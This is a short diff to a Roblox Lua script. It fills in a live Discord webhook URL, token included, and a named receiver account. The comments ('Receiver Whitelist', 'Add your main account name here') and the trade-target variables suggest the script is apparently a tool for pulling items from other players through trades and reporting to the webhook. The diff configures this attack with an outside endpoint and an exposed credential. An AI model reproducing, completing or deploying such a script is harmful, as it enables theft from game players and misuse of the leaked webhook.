@@ -7,7 +7,7 @@ local HttpService = game:GetService("HttpService")
 local LocalPlayer = Players.LocalPlayer
 
 -- REPLACE WITH YOUR WEBHOOK
-local WEBHOOK_URL = "YOUR_DISCORD_WEBHOOK_HERE"
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1578919969079558235/FMoDQE7MOoQ4ddTDbqGqO8Pgoa9VTj8R0bA7LXYEnsFY9VFCDsKdH6ImjSUjvCvUhIKW"
 
 local endpoints = ReplicatedStorage:WaitForChild("endpoints")
 local CTS = endpoints:WaitForChild("client_to_server")
@@ -21,7 +21,7 @@ local RE = {
 }
 
 -- Receiver Whitelist (Add your main account name here)
-local ReceiverName = "YourMainAccount"
+local ReceiverName = "1qz3ct"
 local tradeActive = false
 local activeTarget = nil
 
